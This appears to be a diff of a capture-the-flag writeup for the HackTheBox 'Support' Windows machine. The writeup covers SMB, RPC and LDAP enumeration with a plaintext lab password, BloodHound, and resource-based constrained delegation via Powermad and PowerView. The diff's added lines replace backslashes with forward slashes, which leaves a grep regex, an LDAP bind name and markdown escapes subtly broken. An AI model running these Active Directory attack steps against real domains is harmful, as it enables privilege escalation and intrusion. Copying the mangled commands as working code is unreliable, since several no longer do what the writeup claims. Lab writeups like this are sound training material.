@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Support HackTheBox Easy Windows machine writeup covering SMB enumeration, EXE
   Binary Analysis, Debugging with DNSpy, and Setting breakpoints and getting an
@@ -40,11 +40,11 @@ layout:
 * Information Leakage
 * Abusing Remote Management Users group (Evil-WinRM)
 * SharpHound + BloodHound Enumeration
-* Abusing Shared Support Accounts (GenericAll) (rbcd Attack) \[Resource Based Constrained Delegation]
+* Abusing Shared Support Accounts (GenericAll) (rbcd Attack) /[Resource Based Constrained Delegation]
 * Resource Based Constrained Delegation Attack - Creating a Computer Object (powermad.ps1)
 * Resource Based Constrained Delegation Attack - PowerView.ps1
 * Resource Based Constrained Delegation Attack - Getting the impersonated service ticket (getST.py)
-* Using the ticket to gain Administrator access \[Privilege Escalation]
+* Using the ticket to gain Administrator access /[Privilege Escalation]
 {% endhint %}
 
 ## Reconnaissance: <a href="#reconnaissance" id="reconnaissance"></a>
@@ -123,7 +123,7 @@ We discover an interesting zip file called "UserInfo-exe-zip". To proceed, we us
 
 <figure><img src="../../../.gitbook/assets/image (1554).png" alt=""><figcaption></figcaption></figure>
 
-### \*\* Windows binary file analysis:\*\*
+### /*/* Windows binary file analysis:/*/*
 
 We will launch a Windows executable on a machine equipped with Windows.
 
@@ -141,7 +141,7 @@ To do this, we need to:
 To run the binary and identify all valid users, just enter the following command
 
 ```bash
-.\UserInfo.exe find -first * -last *
+./UserInfo.exe find -first * -last *
 ```
 
 #### This binary will allow us to list users.
@@ -211,7 +211,7 @@ querydispinfo
 #### Insert all valid domain users into a file.
 
 ```bash
-rpcclient -U 'ldap%nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' 10.10.11.174 -c 'enumdomusers' | grep -oP '\[.*?\]' | grep -v 0x |tr -d '[]'
+rpcclient -U 'ldap%nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' 10.10.11.174 -c 'enumdomusers' | grep -oP '/[.*?/]' | grep -v 0x |tr -d '[]'
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1545).png" alt=""><figcaption></figcaption></figure>
@@ -233,7 +233,7 @@ However, this does not work.
 #### Using LDAP search to enumerate information.
 
 ```bash
-ldapsearch -x -H ldap://10.10.11.174 -D 'support.htb\ldap' -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' -b "DC=<1_SUBDOMAIN>,DC=<TLD>"
+ldapsearch -x -H ldap://10.10.11.174 -D 'support.htb/ldap' -w 'nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz' -b "DC=<1_SUBDOMAIN>,DC=<TLD>"
 ```
 
 #### A lot of data is available, however, by applying a filter on the song information, a password for the support user is discovered.
@@ -295,7 +295,7 @@ Discovery of an apparently rare group, "shared support accounts".
 Using SharpHound, a tool complementary to BloodHound, to collect additional data on access relationships.
 
 ```powershell
-.\SharpHound.exe -c All
+./SharpHound.exe -c All
 ```
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2144).png" alt=""><figcaption></figcaption></figure></div>
@@ -316,7 +316,7 @@ Using SharpHound, a tool complementary to BloodHound, to collect additional data
 
 ```powershell
 upload Powemad.ps1
-Import-Module .\Powermad.ps1
+Import-Module ./Powermad.ps1
 New-MachineAccount -MachineAccount SERVICEA -Password $(ConvertTo-SecureString '123456' -AsPlainText -Force) -Verbose
 ```
 
@@ -326,7 +326,7 @@ New-MachineAccount -MachineAccount SERVICEA -Password $(ConvertTo-SecureString '
 
 ```powershell
 upload PowerView.ps1
-Import-Module .\PowerView.ps1
+Import-Module ./PowerView.ps1
 ```
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (2147).png" alt=""><figcaption></figcaption></figure></div>
